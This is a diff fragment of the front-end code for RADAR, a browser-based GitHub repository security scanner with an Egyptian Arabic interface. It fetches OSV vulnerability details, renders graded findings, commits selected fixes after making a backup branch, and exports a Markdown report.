+    const ids = [...new Set(hits.flatMap(h => h.ids))].slice(0, 150);
+    const det = new Map();
+    let got = 0;
+    await pool(ids, 6, async id => {
+      try { const r = await fetch(OSV + '/vulns/' + encodeURIComponent(id)); if (r.ok) det.set(id, await r.json()); } catch (e) {}
+      prog(3, `${++got} / ${ids.length}`, 0.5 + got / ids.length / 2);
+    });
+    for (const h of hits) {
+      const vulns = h.ids.map(id => det.get(id) || { id }).map(v => ({ id: v.id, summary: v.summary || '', sev: K.osvSeverity(v), fixed: v.affected ? K.fixedVersion(v, h.dep) : null }));
+      const worst = K.SEV_ORDER.find(s => vulns.some(v => v.sev === s)) || 'medium';
+      const fixedAll = vulns.map(v => v.fixed).filter(Boolean).sort(K.cmpVer).pop() || null;
+      const fix = h.dep.direct && fixedAll ? K.depBumpFix(h.dep, fixedAll, S.texts.get(h.dep.manifest)) : null;
+      S.findings.push({ rule: 'dep', cat: 'deps', sev: h.dep.direct ? worst : K.SEV_ORDER[Math.min(3, K.SEV_ORDER.indexOf(worst) + 1)],
+        file: h.dep.manifest || h.dep.source, line: 0, test: false, snippet: [], dep: h.dep, vulns, fixedAll, fix });
+    }
+  }
+
+  /* ---------- التقرير ---------- */
+  const blobUrl = (f, line) => `https://github.com/${S.owner}/${S.repo}/blob/${S.sha}/${enc(f)}${line ? '#L' + line : ''}`;
+  function visible() {
+    const q = $('q').value.trim().toLowerCase(), cat = $('cat').value, hide = $('hideTests').checked;
+    return S.findings.filter(f => sevOn[f.sev] && (!cat || f.cat === cat) && !(hide && f.test) &&
+      (!q || f.file.toLowerCase().includes(q) || (K.ruleById(f.rule)?.title || f.dep?.name || '').toLowerCase().includes(q)));
+  }
+  function render() {
+    const F = S.findings, { score, grade } = S.result;
+    const cnt = s => F.filter(f => f.sev === s).length;
+    $('grade').textContent = grade;
+    $('scoreTxt').textContent = score + ' / 100';
+    $('stamp').classList.toggle('good', grade === 'A' || grade === 'B');
+    const crit = cnt('critical'), high = cnt('high');
+    const N = (n, one, two, few, many) => n === 1 ? one : n === 2 ? two : n <= 10 ? `${n} ${few}` : `${n} ${many}`;
+    $('headline').textContent = !F.length ? 'مالقيناش ثغرات من اللي بندوّر عليها' :
+      crit ? N(crit, 'ثغرة حرجة', 'ثغرتين حرجين', 'ثغرات حرجة', 'ثغرة حرجة') + ' محتاجة تتصلح النهارده'
+      : high ? N(high, 'ثغرة', 'ثغرتين', 'ثغرات', 'ثغرة') + ' خطورتها عالية'
+      : N(F.length, 'ملاحظة أمان واحدة', 'ملاحظتين أمان', 'ملاحظات أمان', 'ملاحظة أمان') + ' — مفيش حاجة حرجة';
+    $('meta').innerHTML = [
+      `<a href="https://github.com/${esc(S.owner)}/${esc(S.repo)}" target="_blank" rel="noopener noreferrer" class="mono">${esc(S.owner)}/${esc(S.repo)}</a>`,
+      `<span class="mono">${esc(S.ref)}@${esc(S.sha.slice(0, 7))}</span>`,
+      `<span>${S.fileCount} ملف اتفحص${S.depCount ? ` · ${S.depCount} مكتبة` : ''}</span>`,
+      `<span>${(S.ms / 1000).toFixed(1)} ث</span>`].join('');
+    $('counts').innerHTML = K.SEV_ORDER.map(s => `<div class="count" style="--c:${SEV_C[s]}"><b>${cnt(s)}</b><span>${K.SEV[s].label}</span></div>`).join('');
+    $('plat').innerHTML = (S.platforms || []).map(p => `<span>${esc(p)}</span>`).join('');
+    $('sevTogs').innerHTML = K.SEV_ORDER.map(s => `<button class="tog" type="button" data-s="${s}" aria-pressed="${sevOn[s]}" style="--c:${SEV_C[s]}"><i></i>${K.SEV[s].label} ${cnt(s)}</button>`).join('');
+    const cats = [...new Set(F.map(f => f.cat))];
+    $('cat').innerHTML = '<option value="">كل الأنواع</option>' + cats.map(c => `<option value="${c}">${esc(K.CATS[c])} (${F.filter(f => f.cat === c).length})</option>`).join('');
+    const notes = [...S.notes];
+    if (!S.isBranch) notes.push('ده مش branch (tag أو commit) — الإصلاح التلقائي مقفول، افحص branch عشان تقدر ترفع.');
+    $('notes').innerHTML = notes.map(esc).join('<br>'); show('notes', notes.length > 0);
+    show('tools', F.length > 0);
+    renderGroups(); updateDock();
+  }
+
+  function occHtml(f) {
+    const r = K.ruleById(f.rule);
+    const head = `<header><a href="${esc(blobUrl(f.file, f.line))}" target="_blank" rel="noopener noreferrer">${esc(f.file)}${f.line ? ':' + f.line : ''}</a>
+      <span>${f.test ? '<span class="tag">ملف تست / أمثلة</span> ' : ''}${r && f.sev !== r.sev ? `<span class="pill" style="--c:${SEV_C[f.sev]}">${K.SEV[f.sev].label}</span>` : ''}</span></header>`;
+    const src = f.snippet.length ? `<pre class="src">${f.snippet.map(l => `<span class="${l.hit ? 'hit' : ''}"><em>${l.n}</em>${esc(l.t)}</span>`).join('')}</pre>` : '';
+    return `<div class="occ">${head}${src}${fixHtml(f)}</div>`;
+  }
+  function fixHtml(f) {
+    if (!f.fix || !S.isBranch) return '';
+    const x = f.fix;
+    const body = x.del ? `<pre class="del">- ${esc(f.file)} (هيتمسح)</pre>` : `<pre class="del">- ${esc(x.from.trim())}</pre><pre class="add">+ ${esc(x.to.trim())}</pre>`;
+    return `<div class="diff"><label class="fixchk"><input type="checkbox" data-fix="${f.i}" ${S.selected.has(f.i) ? 'checked' : ''}> صلّحها${x.safe ? '' : ' <span class="tag">راجعها</span>'}</label>${body}${x.note ? `<div class="note">${esc(x.note)}</div>` : ''}</div>`;
+  }
+  function depHtml(f) {
+    const d = f.dep;
+    return `<div class="occ"><header><span class="mono" dir="ltr">${esc(d.name)}@${esc(d.version)}</span>
+      <span class="tag">${esc(d.eco)}${d.direct ? '' : ' · مكتبة فرعية'}</span>${f.fixedAll ? `<span>الحل: حدّث لـ <b class="mono">${esc(f.fixedAll)}</b> أو أحدث</span>` : '<span class="hint">مفيش نسخة مصلّحة لسه</span>'}</header>
+      <ul class="vulns">${f.vulns.slice(0, 8).map(v => `<li><span class="pill" style="--c:${SEV_C[v.sev]}">${K.SEV[v.sev].label}</span><a class="mono" href="https://osv.dev/vulnerability/${encodeURIComponent(v.id)}" target="_blank" rel="noopener noreferrer">${esc(v.id)}</a><span dir="auto">${esc(v.summary)}</span></li>`).join('')}${f.vulns.length > 8 ? `<li class="hint">+ ${f.vulns.length - 8} ثغرة تانية</li>` : ''}</ul>
+      ${fixHtml(f)}</div>`;
+  }
+  function renderGroups() {
+    const list = visible();
+    if (!S.findings.length) {
+      $('groups').innerHTML = `<div class="empty"><h3>نضيف من القواعد اللي عندنا</h3><p class="hint">RADAR مالقاش أي نمط من ${K.RULES.length + K.FILE_RULES.length} قاعدة. ده مش ضمان إن الكود آمن 100% — ثغرات المنطق (مين يقدر يشوف إيه) محتاجة مراجعة بعينك.</p></div>`;
+      return;
+    }
+    if (!list.length) { $('groups').innerHTML = `<div class="empty"><h3>مفيش نتايج بالفلتر ده</h3><p class="hint">غيّر الخطورة أو النوع أو امسح البحث.</p></div>`; return; }
+    const groups = new Map();
+    for (const f of list) { const k = f.rule === 'dep' ? 'dep|' + f.dep.eco + f.dep.name : f.rule; if (!groups.has(k)) groups.set(k, []); groups.get(k).push(f); }
+    const arr = [...groups.values()].map(g => ({ g, sev: K.SEV_ORDER.find(s => g.some(f => f.sev === s)) }))
+      .sort((a, b) => K.SEV[a.sev].rank - K.SEV[b.sev].rank || b.g.length - a.g.length);
+    $('groups').innerHTML = arr.map(({ g, sev }, gi) => {
+      const f0 = g[0];
+      if (f0.rule === 'dep') {
+        return `<details class="group" ${gi < 6 ? 'open' : ''}><summary><span class="pill" style="--c:${SEV_C[sev]}">${K.SEV[sev].label}</span><h3>مكتبة <span class="mono" dir="ltr">${esc(f0.dep.name)}</span> فيها ${f0.vulns.length} ثغرة معروفة</h3><span class="cnt">${esc(K.CATS.deps)}</span></summary>
+          <div class="gbody">${g.map(depHtml).join('')}</div></details>`;
+      }
+      const r = K.ruleById(f0.rule);
+      const shown = g.slice(0, 30);
+      return `<details class="group" ${gi < 6 ? 'open' : ''}><summary><span class="pill" style="--c:${SEV_C[sev]}">${K.SEV[sev].label}</span><h3>${esc(r.title)}</h3><span class="cnt">${g.length}×</span></summary>
+        <div class="gbody"><div class="explain"><div class="why"><b>ليه خطر</b>${esc(r.why)}</div><div class="how"><b>الحل</b>${esc(r.fix)}</div></div>
+        ${shown.map(occHtml).join('')}${g.length > shown.length ? `<p class="hint more">+ ${g.length - shown.length} مكان تاني بنفس المشكلة — استخدم البحث تشوفهم.</p>` : ''}</div></details>`;
+    }).join('');
+  }
+
+  $('sevTogs').addEventListener('click', e => { const b = e.target.closest('[data-s]'); if (!b) return; sevOn[b.dataset.s] = !sevOn[b.dataset.s]; b.setAttribute('aria-pressed', sevOn[b.dataset.s]); renderGroups(); });
+  let qT; $('q').addEventListener('input', () => { clearTimeout(qT); qT = setTimeout(renderGroups, 150); });
+  $('cat').addEventListener('change', renderGroups);
+  $('hideTests').addEventListener('change', renderGroups);
+  $('groups').addEventListener('change', e => {
+    const c = e.target.closest('[data-fix]'); if (!c) return;
+    const i = +c.dataset.fix; c.checked ? S.selected.add(i) : S.selected.delete(i); updateDock();
+  });
+
+  /* ---------- الإصلاح والرفع ---------- */
+  const fixable = () => S.findings.filter(f => f.fix && S.isBranch);
+  function updateDock() {
+    const sel = fixable().filter(f => S.selected.has(f.i));
+    show('dock', fixable().length > 0);
+    $('dockN').textContent = sel.length;
+    $('dockF').textContent = new Set(sel.map(f => f.file)).size;
+    $('openFix').disabled = !sel.length;
+  }
+  function setAll(pred) { S.selected = new Set(fixable().filter(pred).map(f => f.i)); renderGroups(); updateDock(); }
+  $('selSafe').addEventListener('click', () => setAll(f => f.fix.safe));
+  $('selNone').addEventListener('click', () => setAll(() => false));
+
+  function planChanges() {
+    const sel = fixable().filter(f => S.selected.has(f.i));
+    const fixes = sel.map(f => f.fix.del ? { file: f.file, del: true } : { file: f.file, ...f.fix });
+    return { sel, ...K.applyFixes(S.texts, fixes) };
+  }
+  $('openFix').addEventListener('click', () => {
+    const { sel, changes, skipped } = planChanges();
+    const files = [...changes.keys()];
+    $('fixBody').innerHTML = `<div class="warn">هيتعمل Commit مباشر على <b class="mono">${esc(S.ref)}</b> في <b class="mono">${esc(S.owner)}/${esc(S.repo)}</b>. قبلها RADAR هيعمل نسخة احتياطية في branch جديد، فتقدر ترجع في أي وقت.${sel.some(f => f.cat === 'secrets') ? '<br><b>مهم:</b> المفاتيح اللي اتكشفت لسه موجودة في تاريخ الـ commits — لازم تغيّرها من لوحة الخدمة.' : ''}</div>` +
+      (skipped.length ? `<p class="hint">${skipped.length} إصلاح اتداخل مع إصلاح تاني في نفس السطر واتساب — افحص تاني بعد الرفع.</p>` : '') +
+      files.map(p => {
+        const v = changes.get(p);
+        const items = sel.filter(f => f.file === p && !f.fix.del);
+        const body = v === null ? `<pre class="del">الملف هيتمسح من الريبو</pre>` : p === '.gitignore' && !items.length ? `<pre class="add">${esc(v.split('\n').slice(-6).join('\n'))}</pre>` :
+          items.map(f => `<pre class="del">- ${esc(f.fix.from.trim())}</pre><pre class="add">+ ${esc(f.fix.to.trim())}</pre>`).join('');
+        return `<div class="fileblk"><h4>${esc(p)}</h4><div class="diff" style="border:0;padding:0">${body}</div></div>`;
+      }).join('');
+    $('commitMsg').value = `RADAR: إصلاح ${sel.length} ثغرة أمنية`;
+    show('fixFoot', true); $('doFix').disabled = !files.length; $('doFix').textContent = 'ارفع على ' + S.ref;
+    $('fixDlg').showModal();
+  });
+  $('cancelFix').addEventListener('click', () => $('fixDlg').close());
+
+  function stamp() { const d = new Date(), z = n => String(n).padStart(2, '0'); return `${d.getFullYear()}${z(d.getMonth() + 1)}${z(d.getDate())}-${z(d.getHours())}${z(d.getMinutes())}${z(d.getSeconds())}`; }
+  $('doFix').addEventListener('click', async () => {
+    const { changes } = planChanges();
+    const btn = $('doFix'); btn.disabled = true; $('cancelFix').disabled = true;
+    const base = `/repos/${S.owner}/${S.repo}`;
+    const say = t => { btn.textContent = t; };
+    try {
+      say('بنتأكد إن الريبو متغيرش…');
+      const head = await gh(`${base}/git/ref/heads/${enc(S.ref)}`);
+      if (head.object.sha !== S.sha) throw new GhError('حد رفع تعديلات على الـ branch بعد الفحص. افحص تاني الأول عشان منمسحش شغله.', 409);
+      say('بنعمل نسخة احتياطية…');
+      const backup = 'radar-backup-' + stamp();
+      await gh(`${base}/git/refs`, { method: 'POST', body: JSON.stringify({ ref: 'refs/heads/' + backup, sha: S.sha }) });
+      say('بنجهّز الملفات…');
+      const tree = [...changes].map(([path, content]) => content === null
+        ? { path, mode: S.modes.get(path) || '100644', type: 'blob', sha: null }
+        : { path, mode: S.modes.get(path) || '100644', type: 'blob', content });
+      const nt = await gh(`${base}/git/trees`, { method: 'POST', body: JSON.stringify({ base_tree: S.treeSha, tree }) });
+      const msg = $('commitMsg').value.trim() || 'RADAR: إصلاح ثغرات أمنية';
+      const nc = await gh(`${base}/git/commits`, { method: 'POST', body: JSON.stringify({ message: msg + '\n\nنسخة احتياطية قبل الإصلاح: ' + backup, tree: nt.sha, parents: [S.sha] }) });
+      say('بنرفع…');
+      await gh(`${base}/git/refs/heads/${enc(S.ref)}`, { method: 'PATCH', body: JSON.stringify({ sha: nc.sha, force: false }) });
+      $('fixBody').innerHTML = `<div class="okbox"><b>اترفع ✓</b><br>${changes.size} ملف اتعدّل في commit <a class="mono" href="https://github.com/${esc(S.owner)}/${esc(S.repo)}/commit/${esc(nc.sha)}" target="_blank" rel="noopener noreferrer">${esc(nc.sha.slice(0, 7))}</a>.<br>
+        النسخة القديمة محفوظة في <a class="mono" href="https://github.com/${esc(S.owner)}/${esc(S.repo)}/tree/${esc(backup)}" target="_blank" rel="noopener noreferrer">${esc(backup)}</a> — لو حاجة باظت، اعمل منه Pull Request أو Revert للـ commit.</div>
+        <p><button class="btn" type="button" id="rescan">افحص الريبو تاني</button></p>`;
+      show('fixFoot', false);
+      $('rescan').addEventListener('click', () => { $('fixDlg').close(); $('repo').value = `https://github.com/${S.owner}/${S.repo}`; $('branch').value = S.ref; $('scanForm').requestSubmit(); });
+    } catch (err) {
+      $('fixBody').insertAdjacentHTML('afterbegin', `<p class="err" role="alert">${esc(err.message)}</p>`);
+    } finally { btn.disabled = false; btn.textContent = 'ارفع على ' + S.ref; $('cancelFix').disabled = false; }
+  });
+  $('fixDlg').addEventListener('close', () => { show('fixFoot', true); });
+
+  /* ---------- التصدير ---------- */
+  function markdown() {
+    const F = S.findings;
+    let md = `# تقرير RADAR — ${S.owner}/${S.repo}\n\n- الـ branch: \`${S.ref}\` @ \`${S.sha.slice(0, 7)}\`\n- الدرجة: **${S.result.grade}** (${S.result.score}/100)\n- ` +
+      K.SEV_ORDER.map(s => `${K.SEV[s].label}: ${F.filter(f => f.sev === s).length}`).join(' · ') + '\n\n';
+    for (const s of K.SEV_ORDER) for (const f of F.filter(x => x.sev === s)) {
+      if (f.rule === 'dep') md += `- **[${K.SEV[s].label}]** مكتبة \`${f.dep.name}@${f.dep.version}\` (${f.dep.eco}) — ${f.vulns.map(v => v.id).join(', ')}${f.fixedAll ? ` — حدّث لـ ${f.fixedAll}` : ''}\n`;
+      else { const r = K.ruleById(f.rule); md += `- **[${K.SEV[s].label}]** ${r.title} — \`${f.file}${f.line ? ':' + f.line : ''}\`\n  - الحل: ${r.fix}\n`; }
+    }
+    return md;
+  }
+  $('copyMd').addEventListener('click', async () => {
+    try { await navigator.clipboard.writeText(markdown()); $('copyMd').textContent = 'اتنسخ ✓'; }
+    catch (e) { $('copyMd').textContent = 'النسخ اترفض'; }
+    setTimeout(() => { $('copyMd').textContent = 'انسخ التقرير'; }, 1800);
+  });
+  $('dlMd').addEventListener('click', () => {
+    const a = document.createElement('a');
+    a.href = URL.createObjectURL(new Blob([markdown()], { type: 'text/markdown' }));
+    a.download = `radar-${S.repo}-${S.sha.slice(0, 7)}.md`; a.click();
+    setTimeout(() => URL.revokeObjectURL(a.href), 1000);
+  });
+
+  /* ---------- البداية ---------- */
+  const saved = store.get('radar.t');
+  if (saved) {
+    $('gateBtn').disabled = true; $('gateBtn').textContent = 'بنتأكد من التوكن…';
+    signIn(saved, !!(function () { try { return localStorage.getItem('radar.t'); } catch (e) { return null; } })())
+      .catch(err => { store.del('radar.t'); showErr('gateErr', err.message); })
+      .finally(() => { $('gateBtn').disabled = false; $('gateBtn').textContent = 'دخول'; });
+  }
+}
+
+</script>
+</body>
+</html>
